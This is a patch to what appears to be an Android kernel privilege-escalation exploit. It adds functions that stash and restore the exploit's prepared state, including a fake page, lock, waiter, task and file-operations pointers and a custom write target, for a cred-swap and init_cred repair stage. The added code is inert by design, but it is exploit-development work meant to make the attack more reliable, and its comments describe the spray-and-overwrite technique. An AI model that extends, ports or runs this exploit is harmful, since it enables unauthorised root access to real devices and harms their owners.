@@ -1,0 +1,84 @@
+Subject: [PATCH 0005 step 1/N] prebuilt-page stash -- inert state capture
+
+Adds the state half of upstream stash_prebuilt_page/activate_prebuilt_page.
+DELIBERATELY INERT: no call sites, so behaviour must stay identical.
+
+--- a/src/core/util.c
++++ b/src/core/util.c
+@@ -3046,0 +3047,76 @@
++
++/* ---- prebuilt page stash (upstream stash_prebuilt_page/activate_prebuilt_page)
++ *
++ * Upstream prepares the W2b repair page BEFORE the cred swap, stashes it, and
++ * later only activates it: one route, no respray.  This port instead runs
++ * retry_write_stage("W2b: repair init_cred+8", rep, 1, 15, ...), which sprays a
++ * fresh page per attempt -- and in the untrusted_app domain every attempt costs
++ * another PI walk.  These functions are the state half of the port: capture
++ * every global prepare_skb_payload() left behind, and put them back so the
++ * route can run on the page we already hold.
++ *
++ * Added WITHOUT call sites on purpose (step 1 of the change): this must build,
++ * and behaviour must stay identical, before anything uses it.
++ */
++struct gl_prebuilt_page {
++  int valid;
++  int child_node;
++  int custom_write;
++  uintptr_t custom_target;
++  uintptr_t page_base, last_mm_struct;
++  uintptr_t fake_lock, fake_lock2, fake_w0, fake_w02;
++  uintptr_t fake_task, fake_task2, fake_fops, fake_dst;
++  uintptr_t fake_parent, fake_right, fake_left;
++};
++static struct gl_prebuilt_page g_prebuilt;
++
++void prebuilt_page_stash(void) {
++  g_prebuilt.child_node = pselect_child_node;
++  g_prebuilt.custom_write = pselect_custom_write;
++  g_prebuilt.custom_target = pselect_custom_target;
++  g_prebuilt.page_base = page_base;
++  g_prebuilt.last_mm_struct = last_mm_struct;
++  g_prebuilt.fake_lock = fake_lock;
++  g_prebuilt.fake_lock2 = fake_lock2;
++  g_prebuilt.fake_w0 = fake_w0;
++  g_prebuilt.fake_w02 = fake_w02;
++  g_prebuilt.fake_task = fake_task;
++  g_prebuilt.fake_task2 = fake_task2;
++  g_prebuilt.fake_fops = fake_fops;
++  g_prebuilt.fake_dst = fake_dst;
++  g_prebuilt.fake_parent = fake_parent;
++  g_prebuilt.fake_right = fake_right;
++  g_prebuilt.fake_left = fake_left;
++  g_prebuilt.valid = page_base != 0;
++  pr_info("prebuilt: stashed page=%016zx lock=%016zx waiter=%016zx "
++          "task=%016zx valid=%d\n", (size_t)page_base, (size_t)fake_lock,
++          (size_t)fake_w0, (size_t)fake_task, g_prebuilt.valid);
++}
++
++int prebuilt_page_activate(void) {
++  if (!g_prebuilt.valid) {
++    pr_warning("prebuilt: nothing stashed\n");
++    return 0;
++  }
++  pselect_child_node = g_prebuilt.child_node;
++  pselect_custom_write = g_prebuilt.custom_write;
++  pselect_custom_target = g_prebuilt.custom_target;
++  page_base = g_prebuilt.page_base;
++  last_mm_struct = g_prebuilt.last_mm_struct;
++  fake_lock = g_prebuilt.fake_lock;
++  fake_lock2 = g_prebuilt.fake_lock2;
++  fake_w0 = g_prebuilt.fake_w0;
++  fake_w02 = g_prebuilt.fake_w02;
++  fake_task = g_prebuilt.fake_task;
++  fake_task2 = g_prebuilt.fake_task2;
++  fake_fops = g_prebuilt.fake_fops;
++  fake_dst = g_prebuilt.fake_dst;
++  fake_parent = g_prebuilt.fake_parent;
++  fake_right = g_prebuilt.fake_right;
++  fake_left = g_prebuilt.fake_left;
++  pr_info("prebuilt: activated page=%016zx lock=%016zx\n",
++          (size_t)page_base, (size_t)fake_lock);
++  return 1;
++}
++
++int prebuilt_page_valid(void) { return g_prebuilt.valid; }
